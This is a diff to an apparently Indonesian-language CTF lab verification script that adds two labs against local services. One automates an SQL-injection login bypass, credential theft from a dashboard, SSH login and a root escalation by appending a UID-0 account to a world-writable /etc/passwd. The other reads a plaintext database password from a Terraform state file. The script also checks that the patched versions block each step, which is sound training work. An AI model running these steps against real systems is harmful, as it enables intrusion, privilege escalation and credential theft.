@@ -12,8 +12,10 @@ Tanpa argumen = cek semua. Atau: python3 solution/solve_all.py 1 3
 import base64
 import hashlib
 import hmac
+import html
 import json
 import pathlib
+import re
 import socket
 import subprocess
 import sys
@@ -23,12 +25,33 @@ import urllib.parse
 import urllib.request
 
 VULN = {1: "http://127.0.0.1:8001", 2: "http://127.0.0.1:8002",
-        3: "http://127.0.0.1:8003", 4: "http://127.0.0.1:8004"}
+        3: "http://127.0.0.1:8003", 4: "http://127.0.0.1:8004",
+        6: "http://127.0.0.1:8006"}
 PATCHED = {1: "http://127.0.0.1:8011", 2: "http://127.0.0.1:8002",
-           3: "http://127.0.0.1:8013", 4: "http://127.0.0.1:8014"}
+           3: "http://127.0.0.1:8013", 4: "http://127.0.0.1:8014",
+           6: "http://127.0.0.1:8016"}
 LAB5_VULN = ("127.0.0.1", 8023)
 LAB5_PATCHED = ("127.0.0.1", 8024)
 LAB5_ADMIN_PASS = "L4b05-Hard3n3d-Str0ng!"
+LAB6_SSH_VULN = ("127.0.0.1", 8022)
+LAB6_SSH_PATCHED = ("127.0.0.1", 8026)
+LAB6_SSH_USER = "ctf"
+LAB6_SSH_PASS = "Alpwn3d_Ctf_2026"
+LAB6_ROOT_USER = "pwnroot"
+LAB6_ROOT_PASS = "Pwn3d-Alpwned!"
+LAB6_ROOT_HASH = "$5$c4tKl98TUx2IfX56$Ky9QbyVslv9fffqyDRQlc2lSxPxOgsNmBYGv6u2mOz1"
+LAB6_FLAG_USER = "FLAG{alpwned_sqli_ssh_credential_leak_to_user_7c4e1a92}"
+LAB6_FLAG_ROOT = "FLAG{alpwned_passwd_race_to_root_3f9b6d10}"
+
+LAB7_VULN = ("127.0.0.1", 8027)
+LAB7_PATCHED = ("127.0.0.1", 8028)
+LAB7_USER = "kofi"
+LAB7_PASS = "K0fi-Ag3nt-2026!"
+LAB7_STATE_DIR = "/srv/jenkins/workspace/infra/terraform.tfstate.d/prod"
+LAB7_STATE = LAB7_STATE_DIR + "/terraform.tfstate"
+LAB7_BACKUP = LAB7_STATE_DIR + "/terraform.tfstate.backup"
+LAB7_LIVE_PASSWORD = "Pr0d-DB-M4st3r-7c4e1a92"
+LAB7_OLD_PASSWORD = "Pr0d-DB-0ld-3f9b6d10"
 
 GREEN, RED, DIM, RESET = "\033[32m", "\033[31m", "\033[2m", "\033[0m"
 results = []
@@ -523,12 +546,449 @@ def lab5():
               "login admin gagal")
 
 
+# ---------------------------------------------------------------- LAB 6
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    """Ambil respons 303 + Set-Cookie apa adanya (jangan ikuti redirect)."""
+
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+_NOREDIR_OPENER = urllib.request.build_opener(_NoRedirect)
+
+
+def _req_noredir(url, data=None, timeout=8):
+    body = urllib.parse.urlencode(data).encode() if data else None
+    r = urllib.request.Request(url, data=body)
+    try:
+        with _NOREDIR_OPENER.open(r, timeout=timeout) as resp:
+            return resp.status, resp.read().decode("utf-8", "replace"), resp.headers
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode("utf-8", "replace"), e.headers
+    except Exception as e:
+        return 0, str(e), {}
+
+
+def _tcp_alive(host, port):
+    try:
+        with socket.create_connection((host, port), timeout=2):
+            return True
+    except OSError:
+        return False
+
+
+def _flag_preview(text):
+    m = re.search(r"FLAG\{[^}\r\n]*\}", text)
+    return m.group(0) if m else "no flag"
+
+
+class _Lab6SSH:
+    """Klien SSH mini untuk verifikasi Lab 06 (Paramiko)."""
+
+    def __init__(self, host, port, username, password, timeout=6):
+        import paramiko
+        self._paramiko = paramiko
+        self.client = paramiko.SSHClient()
+        self.client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        self.client.connect(
+            host, port=port, username=username, password=password,
+            timeout=timeout, banner_timeout=timeout, auth_timeout=timeout,
+            look_for_keys=False, allow_agent=False,
+        )
+        self.chan = self.client.invoke_shell(width=200, height=50)
+
+    def read_until(self, markers, timeout=6):
+        if isinstance(markers, str):
+            markers = [markers]
+        buf = ""
+        end = time.time() + timeout
+        while time.time() < end:
+            if self.chan.recv_ready():
+                data = self.chan.recv(8192)
+                if not data:
+                    break
+                buf += data.decode("utf-8", "replace")
+                for marker in markers:
+                    if marker in buf:
+                        return buf, marker
+            elif self.chan.closed:
+                break
+            else:
+                time.sleep(0.05)
+        return buf, None
+
+    def run(self, command, prompt, timeout=6):
+        self.chan.sendall((command + "\r").encode("utf-8"))
+        text, marker = self.read_until(prompt, timeout=timeout)
+        return text, marker == prompt
+
+    def su(self, target, password, cur_prompt, root_prompt, timeout=6):
+        self.chan.sendall(("su " + target + "\r").encode("utf-8"))
+        text, marker = self.read_until(["Password: ", cur_prompt], timeout=4)
+        if marker != "Password: ":
+            return False, text
+        self.chan.sendall((password + "\r").encode("utf-8"))
+        text2, marker2 = self.read_until([root_prompt, cur_prompt], timeout=timeout)
+        return marker2 == root_prompt, text + text2
+
+    def close(self):
+        try:
+            self.client.close()
+        except Exception:
+            pass
+
+
+def lab6():
+    print("\nLAB 6 — Alpwned (SQLi -> Dashboard Leak -> SSH -> /etc/passwd Race -> Root)")
+    host = "127.0.0.1"
+    prompt_user = "ctf@alpine-prod:~$ "
+    prompt_root = "pwnroot@alpine-prod:~# "
+    leaked_pass = None
+
+    # --- vulnerable web ---
+    if not alive(VULN[6]):
+        print(f"  {DIM}skip: {VULN[6]} tidak jalan{RESET}")
+    else:
+        code, _, hdrs = _req_noredir(VULN[6] + "/login",
+                                     {"username": "guest", "password": "guest"})
+        ck = get_cookie(hdrs)
+        check("vulnerable: login guest biasa berhasil",
+              code == 303 and ck is not None, f"HTTP {code}")
+
+        code, _, hdrs = _req_noredir(VULN[6] + "/login",
+                                     {"username": "admin' OR '1'='1", "password": "x"})
+        ack = get_cookie(hdrs)
+        check("vulnerable: SQLi login bypass diterima",
+              code == 303 and ack is not None, f"HTTP {code}")
+
+        if ack:
+            code, body, _ = req(VULN[6] + "/dashboard", cookie=ack)
+            check("vulnerable: SQLi membuka Admin Dashboard",
+                  code == 200 and "Admin Dashboard" in body, f"HTTP {code}")
+            leak = (code == 200 and "SSH Port" in body and LAB6_SSH_USER in body
+                    and LAB6_SSH_PASS in body and "8022" in body)
+            check("vulnerable: dashboard bocorkan kredensial SSH", leak)
+            m = re.search(r"<tr><td>Password</td><td><code>([^<]+)</code>",
+                          body)
+            if m:
+                leaked_pass = html.unescape(m.group(1)).strip()
+        else:
+            check("vulnerable: SQLi membuka Admin Dashboard", False, "tidak ada cookie")
+            check("vulnerable: dashboard bocorkan kredensial SSH", False, "tidak ada cookie")
+
+    # --- vulnerable SSH: ctf -> flag user -> passwd race -> root ---
+    ssh_up = _tcp_alive(*LAB6_SSH_VULN)
+    if not ssh_up:
+        print(f"  {DIM}skip: ssh://{LAB6_SSH_VULN[0]}:{LAB6_SSH_VULN[1]} tidak jalan{RESET}")
+    else:
+        try:
+            ssh = _Lab6SSH(host, LAB6_SSH_VULN[1], LAB6_SSH_USER,
+                           leaked_pass or LAB6_SSH_PASS)
+        except Exception as e:
+            ssh = None
+            check("vulnerable: login SSH ctf dengan password dari dashboard",
+                  False, f"{type(e).__name__}: {e}")
+        if ssh is not None:
+            hello, marker = ssh.read_until(prompt_user, timeout=8)
+            logged = (marker == prompt_user)
+            check("vulnerable: login SSH ctf dengan password dari dashboard",
+                  logged, "shell" if logged else hello[-80:].replace("\r", " "))
+
+            if logged:
+                out, ok = ssh.run("id", prompt_user)
+                check("vulnerable: shell SSH sebagai uid 1000(ctf)",
+                      ok and "uid=1000(ctf)" in out)
+
+                out, ok = ssh.run("cat /home/flag-user.txt", prompt_user)
+                check("vulnerable: flag user terbaca di /home/flag-user.txt",
+                      ok and LAB6_FLAG_USER in out, _flag_preview(out))
+
+                out, ok = ssh.run("cat /root/flag-root.txt", prompt_user)
+                check("vulnerable: user biasa tidak bisa baca flag root",
+                      ok and "Permission denied" in out and LAB6_FLAG_ROOT not in out)
+
+                out, ok = ssh.run("ls -l /etc/passwd", prompt_user)
+                check("vulnerable: /etc/passwd world-writable (mode 666)",
+                      ok and "-rw-rw-rw-" in out and "/etc/passwd" in out)
+
+                out, ok = ssh.run("ps aux", prompt_user)
+                check("vulnerable: proses root passwd-reset.sh terlihat",
+                      ok and "passwd-reset.sh" in out and "root" in out)
+
+                root_ok = False
+                for _ in range(8):
+                    payload = (f"echo '{LAB6_ROOT_USER}:{LAB6_ROOT_HASH}:0:0:"
+                               "root:/root:/bin/sh' >> /etc/passwd")
+                    out, ok = ssh.run(payload, prompt_user)
+                    if not ok:
+                        continue
+                    root_ok, _ = ssh.su(LAB6_ROOT_USER, LAB6_ROOT_PASS,
+                                        prompt_user, prompt_root, timeout=6)
+                    if root_ok:
+                        break
+                    time.sleep(0.2)
+                check("vulnerable: akun UID 0 via /etc/passwd + race su berhasil",
+                      root_ok)
+
+                if root_ok:
+                    out, ok = ssh.run("id", prompt_root)
+                    check("vulnerable: shell root (uid=0) didapat",
+                          ok and "uid=0(" in out)
+
+                    out, ok = ssh.run("cat /root/flag-root.txt", prompt_root)
+                    check("vulnerable: flag root terbaca setelah root",
+                          ok and LAB6_FLAG_ROOT in out, _flag_preview(out))
+
+                    out, ok = ssh.run(
+                        "find / -type f -name 'flag*' 2>/dev/null", prompt_root)
+                    both = ("/home/flag-user.txt" in out
+                            and "/root/flag-root.txt" in out)
+                    check("vulnerable: find menemukan kedua file flag", ok and both)
+                else:
+                    check("vulnerable: shell root (uid=0) didapat", False,
+                          "race su gagal")
+                    check("vulnerable: flag root terbaca setelah root", False,
+                          "race su gagal")
+                    check("vulnerable: find menemukan kedua file flag", False,
+                          "race su gagal")
+            else:
+                for name in (
+                    "vulnerable: shell SSH sebagai uid 1000(ctf)",
+                    "vulnerable: flag user terbaca di /home/flag-user.txt",
+                    "vulnerable: user biasa tidak bisa baca flag root",
+                    "vulnerable: /etc/passwd world-writable (mode 666)",
+                    "vulnerable: proses root passwd-reset.sh terlihat",
+                    "vulnerable: akun UID 0 via /etc/passwd + race su berhasil",
+                    "vulnerable: shell root (uid=0) didapat",
+                    "vulnerable: flag root terbaca setelah root",
+                    "vulnerable: find menemukan kedua file flag",
+                ):
+                    check(name, False, "login SSH gagal")
+            ssh.close()
+        else:
+            # Login SSH gagal (kredensial/transport); catat cek turunan gagal.
+            for name in (
+                "vulnerable: shell SSH sebagai uid 1000(ctf)",
+                "vulnerable: flag user terbaca di /home/flag-user.txt",
+                "vulnerable: user biasa tidak bisa baca flag root",
+                "vulnerable: /etc/passwd world-writable (mode 666)",
+                "vulnerable: proses root passwd-reset.sh terlihat",
+                "vulnerable: akun UID 0 via /etc/passwd + race su berhasil",
+                "vulnerable: shell root (uid=0) didapat",
+                "vulnerable: flag root terbaca setelah root",
+                "vulnerable: find menemukan kedua file flag",
+            ):
+                check(name, False, "login SSH gagal")
+
+    # --- patched web ---
+    if not alive(PATCHED[6]):
+        print(f"  {DIM}skip: {PATCHED[6]} tidak jalan{RESET}")
+    else:
+        code, _, hdrs = _req_noredir(PATCHED[6] + "/login",
+                                     {"username": "guest", "password": "guest"})
+        pck = get_cookie(hdrs)
+        check("patched: login guest tetap berfungsi",
+              code == 303 and pck is not None, f"HTTP {code}")
+
+        code, body, _ = req(PATCHED[6] + "/dashboard", cookie=pck)
+        no_leak = (LAB6_SSH_PASS not in body and "SSH Access" not in body
+                   and "Password" not in body)
+        check("patched: dashboard tidak membocorkan kredensial SSH",
+              code == 200 and no_leak, f"HTTP {code}")
+
+        code, _, _ = req(PATCHED[6] + "/admin", cookie=pck)
+        check("patched: panel admin ditolak untuk guest", code == 403,
+              f"HTTP {code}")
+
+        code, _, hdrs = _req_noredir(PATCHED[6] + "/login",
+                                     {"username": "admin' OR '1'='1", "password": "x"})
+        check("patched: payload SQLi ditolak (parameterized query)",
+              code == 401 and get_cookie(hdrs) is None, f"HTTP {code}")
+
+    # --- patched SSH: password auth dimatikan ---
+    if not _tcp_alive(*LAB6_SSH_PATCHED):
+        print(f"  {DIM}skip: ssh://{LAB6_SSH_PATCHED[0]}:{LAB6_SSH_PATCHED[1]} tidak jalan{RESET}")
+        return
+    try:
+        import paramiko
+        pc = paramiko.SSHClient()
+        pc.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        denied = False
+        detail = ""
+        try:
+            pc.connect(
+                host, port=LAB6_SSH_PATCHED[1], username=LAB6_SSH_USER,
+                password=LAB6_SSH_PASS, timeout=4, banner_timeout=4,
+                auth_timeout=4, look_for_keys=False, allow_agent=False,
+            )
+            detail = "login tidak terduga berhasil"
+        except paramiko.AuthenticationException:
+            denied = True
+            detail = "password ditolak"
+        finally:
+            try:
+                pc.close()
+            except Exception:
+                pass
+        check("patched: kredensial SSH bocor ditolak (password auth nonaktif)",
+              denied, detail)
+    except ImportError as e:
+        check("patched: kredensial SSH bocor ditolak (password auth nonaktif)",
+              False, f"paramiko tidak tersedia: {e}")
+
+
+# ---------------------------------------------------------------- LAB 7
+def _lab7_exec(port, command):
+    """Jalankan satu perintah lewat exec SSH di simulator Lab 07."""
+    import paramiko
+    client = paramiko.SSHClient()
+    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    client.connect("127.0.0.1", port=port, username=LAB7_USER, password=LAB7_PASS,
+                   timeout=6, banner_timeout=6, auth_timeout=6,
+                   look_for_keys=False, allow_agent=False)
+    try:
+        _, stdout, _ = client.exec_command(command, timeout=8)
+        text = stdout.read().decode("utf-8", "replace").replace("\r\n", "\n")
+        stdout.channel.recv_exit_status()
+        return text
+    finally:
+        try:
+            client.close()
+        except Exception:
+            pass
+
+
+def lab7():
+    print("\nLAB 7 — The value the plan would not print (Terraform state -> DB password)")
+
+    # --- vulnerable ---
+    if not _tcp_alive(*LAB7_VULN):
+        print(f"  {DIM}skip: ssh://{LAB7_VULN[0]}:{LAB7_VULN[1]} tidak jalan{RESET}")
+    else:
+        try:
+            out = _lab7_exec(LAB7_VULN[1], "whoami")
+            logged = out.strip() == LAB7_USER
+            login_detail = out.strip()
+        except Exception as e:
+            logged, login_detail = False, f"{type(e).__name__}: {e}"
+        check("vulnerable: login SSH kofi@build02", logged, login_detail)
+
+        if logged:
+            out = _lab7_exec(LAB7_VULN[1], "hostname")
+            check("vulnerable: host simulasi build02", out.strip() == "build02",
+                  out.strip())
+
+            out = _lab7_exec(LAB7_VULN[1], "ls " + LAB7_STATE_DIR + "/")
+            both = "terraform.tfstate" in out and "terraform.tfstate.backup" in out
+            check("vulnerable: direktori prod berisi state & backup", both,
+                  out.strip())
+
+            out = _lab7_exec(LAB7_VULN[1], "cat terraform.tfstate.backup")
+            relative_fail = ("No such file or directory" in out
+                             and LAB7_OLD_PASSWORD not in out)
+            check("vulnerable: path relatif dari ~ gagal (salah direktori)",
+                  relative_fail, out.strip().splitlines()[0] if out.strip() else "-")
+
+            out = _lab7_exec(LAB7_VULN[1], "cat " + LAB7_STATE)
+            try:
+                doc = json.loads(out)
+            except Exception:
+                doc = None
+            check("vulnerable: terraform.tfstate terbaca sebagai JSON", doc is not None)
+
+            serial = doc.get("serial") if isinstance(doc, dict) else None
+            attrs, outval = {}, {}
+            if isinstance(doc, dict):
+                try:
+                    attrs = doc["resources"][0]["instances"][0]["attributes"]
+                except Exception:
+                    attrs = {}
+                try:
+                    outval = doc["outputs"]["db_master_password"]
+                except Exception:
+                    outval = {}
+            check("vulnerable: serial 42 = state aktif (bukan backup 41)",
+                  serial == 42, str(serial))
+            check("vulnerable: password live ada di atribut resource",
+                  attrs.get("password") == LAB7_LIVE_PASSWORD,
+                  attrs.get("password", "-"))
+            check("vulnerable: output sensitive tetap menyimpan plaintext",
+                  outval.get("sensitive") is True
+                  and outval.get("value") == LAB7_LIVE_PASSWORD,
+                  outval.get("value", "-"))
+            check("vulnerable: manage_master_user_password=false (password manual)",
+                  attrs.get("manage_master_user_password") is False,
+                  str(attrs.get("manage_master_user_password")))
+
+            out = _lab7_exec(LAB7_VULN[1], "cat " + LAB7_BACKUP)
+            try:
+                bdoc = json.loads(out)
+                battr = bdoc["resources"][0]["instances"][0]["attributes"]
+                backup_old = (bdoc.get("serial") == 41
+                              and battr.get("password") == LAB7_OLD_PASSWORD
+                              and LAB7_LIVE_PASSWORD not in out)
+            except Exception:
+                backup_old = False
+            check("vulnerable: backup berisi password lama (decoy, bukan live)",
+                  backup_old)
+
+            out = _lab7_exec(
+                LAB7_VULN[1],
+                "grep -iE 'password|master|secret' " + LAB7_STATE,
+            )
+            check("vulnerable: grep menemukan password live di state",
+                  LAB7_LIVE_PASSWORD in out, "password line" if LAB7_LIVE_PASSWORD in out else "-")
+
+            out = _lab7_exec(LAB7_VULN[1], "cat /srv/jenkins/workspace/infra/console.log")
+            masked = "(sensitive value)" in out and LAB7_LIVE_PASSWORD not in out
+            check("vulnerable: console plan menyamarkan password (sensitive value)",
+                  masked)
+
+    # --- patched ---
+    if not _tcp_alive(*LAB7_PATCHED):
+        print(f"  {DIM}skip: ssh://{LAB7_PATCHED[0]}:{LAB7_PATCHED[1]} tidak jalan{RESET}")
+        return
+    try:
+        out = _lab7_exec(LAB7_PATCHED[1], "whoami")
+        plogged = out.strip() == LAB7_USER
+        pdetail = out.strip()
+    except Exception as e:
+        plogged, pdetail = False, f"{type(e).__name__}: {e}"
+    check("patched: login SSH kofi@build02 tetap berfungsi", plogged, pdetail)
+    if not plogged:
+        return
+
+    out = _lab7_exec(LAB7_PATCHED[1], "cat " + LAB7_STATE)
+    check("patched: state lokal di agent tidak ada / tidak bisa dibaca",
+          "No such file or directory" in out and LAB7_LIVE_PASSWORD not in out,
+          out.strip().splitlines()[0] if out.strip() else "-")
+
+    out = _lab7_exec(
+        LAB7_PATCHED[1],
+        "find /srv/jenkins/workspace/infra -type f -name '*.tfstate*' 2>/dev/null",
+    )
+    check("patched: tidak ada file *tfstate* di workspace agent",
+          "terraform.tfstate" not in out, out.strip() or "kosong")
+
+    out = _lab7_exec(LAB7_PATCHED[1], "cat /srv/jenkins/workspace/infra/main.tf")
+    check("patched: RDS mengelola password (manage_master_user_password = true)",
+          "manage_master_user_password   = true" in out
+          and LAB7_LIVE_PASSWORD not in out)
+    check("patched: state pindah ke backend S3 terenkripsi KMS",
+          'backend "s3"' in out and "encrypt        = true" in out
+          and "dynamodb_table" in out)
+
+    out = _lab7_exec(LAB7_PATCHED[1], "cat /srv/jenkins/workspace/infra/console.log")
+    check("patched: console plan hanya menampilkan (sensitive value)",
+          "(sensitive value)" in out and LAB7_LIVE_PASSWORD not in out)
+
+
 def main():
-    which = [int(a) for a in sys.argv[1:]] or [1, 2, 3, 4, 5]
+    which = [int(a) for a in sys.argv[1:]] or [1, 2, 3, 4, 5, 6, 7]
     print("Verifikasi lab cyber-ctf" + "\n" + "=" * 52)
     t0 = time.time()
     for n in which:
-        {1: lab1, 2: lab2, 3: lab3, 4: lab4, 5: lab5}[n]()
+        {1: lab1, 2: lab2, 3: lab3, 4: lab4, 5: lab5, 6: lab6, 7: lab7}[n]()
     ok = sum(1 for _, o in results if o)
     tot = len(results)
     print("\n" + "=" * 52)
